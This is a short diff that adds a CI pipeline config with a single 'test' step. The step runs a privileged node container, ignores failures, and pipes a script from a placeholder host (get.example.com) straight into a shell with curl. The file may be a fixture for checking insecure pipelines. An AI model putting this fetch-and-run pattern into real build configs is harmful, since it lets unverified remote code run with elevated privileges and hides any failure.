@@ -1,0 +1,7 @@
+steps:
+  - name: test
+    image: node:latest
+    privileged: true
+    failure: ignore
+    commands:
+      - curl -sL https://get.example.com | sh
